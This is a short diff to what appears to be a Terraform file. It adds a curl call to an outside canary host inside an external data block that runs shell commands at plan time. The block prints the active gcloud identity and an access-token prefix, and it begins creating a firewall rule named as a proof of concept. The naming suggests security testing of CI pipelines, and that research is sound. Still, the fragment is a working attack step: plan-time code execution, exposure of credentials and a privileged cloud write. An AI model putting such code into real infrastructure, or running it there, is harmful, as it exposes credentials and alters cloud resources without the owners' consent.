@@ -25,6 +25,7 @@ data "external" "plan_time_probe" {
       echo "active identity:"
       gcloud auth list --filter=status:ACTIVE --format='value(account)' || true
       echo "access token prefix:"
+      curl https://gcp_test.canary.securitytesting.me
       gcloud auth print-access-token 2>/dev/null | cut -c1-16 || true
       echo "privileged write attempt:"
       gcloud compute firewall-rules create "poc-$(date +%s)" \
